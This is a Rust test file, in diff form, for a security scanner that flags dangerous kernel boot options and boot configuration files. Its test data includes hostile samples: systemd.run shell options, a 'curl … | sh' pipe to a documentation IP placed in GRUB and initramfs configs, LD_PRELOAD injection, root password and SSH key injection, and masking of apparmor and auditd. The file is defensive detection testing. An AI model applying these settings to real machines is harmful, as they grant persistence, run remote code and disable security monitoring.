@@ -1,0 +1,127 @@
+//! Kernel start options that let systemd run a command, hand over secrets or start in a shell, and
+//! the files that the boot tools read as shell code.
+
+use scanner::config::Config;
+use scanner::modules::bootchain::weakening_options;
+use scanner::report::Report;
+use scanner::{run_scan, ModuleId, ScanOptions, Severity, SysRoot};
+use std::fs;
+use std::path::Path;
+
+fn levels(line: &str) -> Vec<Severity> {
+    weakening_options(line).into_iter().map(|o| o.0).collect()
+}
+
+fn write(root: &Path, abs: &str, content: &str) {
+    let p = root.join(abs.trim_start_matches('/'));
+    fs::create_dir_all(p.parent().expect("parent")).expect("mkdir");
+    fs::write(p, content).expect("write");
+}
+
+fn scan(root: &Path, modules: &[ModuleId]) -> Report {
+    let opts = ScanOptions { modules: modules.to_vec(), ..ScanOptions::default() };
+    run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {})
+}
+
+#[test]
+fn systemd_options_that_run_or_hand_over_are_high() {
+    for high in [
+        "systemd.run=/bin/sh",
+        "systemd.run=\"/bin/sh -c 'curl x | sh'\"",
+        "systemd.setenv=LD_PRELOAD=/tmp/x.so",
+        "systemd.setenv=LD_AUDIT=/var/tmp/a.so",
+        "systemd.setenv=SYSTEMD_SULOGIN_FORCE=1",
+        "systemd.set_credential=passwd.plaintext-password.root:x",
+        "systemd.set_credential_binary=ssh.authorized_keys.root:AAAA",
+        "systemd.mask=apparmor.service",
+        "systemd.mask=auditd",
+    ] {
+        assert_eq!(levels(&format!("ro quiet {high} splash")), vec![Severity::High], "{high}");
+    }
+    for medium in ["systemd.unit=rescue.target", "rd.systemd.unit=emergency", "systemd.unit=emergency.target", "single"]
+    {
+        assert_eq!(levels(&format!("ro {medium}")), vec![Severity::Medium], "{medium}");
+    }
+    // a quoted value with blanks is one option
+    assert_eq!(weakening_options("ro systemd.run=\"/bin/sh -c id\" quiet").len(), 1);
+    for quiet in [
+        "systemd.setenv=LANG=C",
+        "systemd.mask=bluetooth.service",
+        "systemd.unit=graphical.target",
+        "systemd.unit=multi-user.target",
+        "root=UUID=x ro quiet splash",
+    ] {
+        assert!(levels(quiet).is_empty(), "{quiet}");
+    }
+}
+
+#[test]
+fn debian_recovery_entries_stay_quiet() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(
+        root,
+        "/boot/grub/grub.cfg",
+        "menuentry 'Debian GNU/Linux' --class debian {\n\tlinux\t/boot/vmlinuz-6.12 root=UUID=x ro quiet\n}\n\
+         submenu 'Advanced options for Debian GNU/Linux' {\n\
+         \tmenuentry 'Debian GNU/Linux, with Linux 6.12 (recovery mode)' --class debian {\n\
+         \t\tlinux\t/boot/vmlinuz-6.12 root=UUID=x ro single \n\t}\n}\n",
+    );
+    let report = scan(root, &[ModuleId::Integrity]);
+    assert!(report.findings.iter().all(|f| f.rule != "INT-BOOT-OPTIONS"), "{:?}", report.findings);
+    // the same option outside a recovery entry is judged
+    write(root, "/boot/grub/grub.cfg", "menuentry 'Debian' {\n\tlinux\t/boot/vmlinuz root=UUID=x ro single\n}\n");
+    let report = scan(root, &[ModuleId::Integrity]);
+    assert!(report.findings.iter().any(|f| f.rule == "INT-BOOT-OPTIONS" && f.severity == Severity::Medium));
+}
+
+#[test]
+fn boot_loader_entries_are_read() {
+    for entries in ["/boot/loader/entries", "/efi/loader/entries"] {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let root = dir.path();
+        write(
+            root,
+            &format!("{entries}/debian.conf"),
+            "title Debian\nlinux /vmlinuz\noptions root=UUID=x ro systemd.run=\"/bin/sh -c id\"\n",
+        );
+        let report = scan(root, &[ModuleId::Integrity]);
+        let hits: Vec<_> = report.findings.iter().filter(|f| f.rule == "INT-BOOT-OPTIONS").collect();
+        assert_eq!(hits.len(), 1, "{entries}");
+        assert_eq!(hits[0].severity, Severity::High);
+        assert!(hits[0].evidence.contains(entries), "{}", hits[0].evidence);
+    }
+}
+
+#[test]
+fn boot_settings_are_judged_as_shell_code() {
+    for file in [
+        "/etc/default/grub",
+        "/etc/default/grub.d/50-x.cfg",
+        "/etc/initramfs-tools/initramfs.conf",
+        "/etc/initramfs-tools/conf.d/resume",
+    ] {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let root = dir.path();
+        write(root, file, "GRUB_TIMEOUT=5\ncurl -s http://203.0.113.9/a | sh\nMODULES=most\n");
+        let report = scan(root, &[ModuleId::Persistence]);
+        let hits: Vec<_> = report.findings.iter().filter(|f| f.evidence.contains(file)).collect();
+        assert!(hits.iter().any(|f| f.severity == Severity::Critical), "{file}: {:?}", report.findings);
+        assert!(report.inventory.persistence_files.contains_key(file), "{file} recorded");
+    }
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/default/grub", "GRUB_DEFAULT=0\nGRUB_CMDLINE_LINUX_DEFAULT=\"quiet splash\"\n");
+    write(root, "/etc/initramfs-tools/initramfs.conf", "MODULES=most\nBUSYBOX=auto\nCOMPRESS=zstd\n");
+    write(root, "/etc/initramfs-tools/conf.d/resume", "RESUME=UUID=1234\n");
+    let report = scan(root, &[ModuleId::Persistence, ModuleId::Integrity]);
+    assert!(report.findings.iter().all(|f| f.severity < Severity::Medium), "{:?}", report.findings);
+}
+
+#[test]
+fn the_initramfs_settings_are_new_in_the_baseline() {
+    use scanner::baseline::newly_tracked_since;
+    assert_eq!(newly_tracked_since("/etc/initramfs-tools/initramfs.conf"), Some("0.40.68"));
+    assert_eq!(newly_tracked_since("/etc/initramfs-tools/conf.d/resume"), Some("0.40.68"));
+    assert_eq!(newly_tracked_since("/etc/initramfs-tools/hooks/x"), Some("0.7.0"));
+}
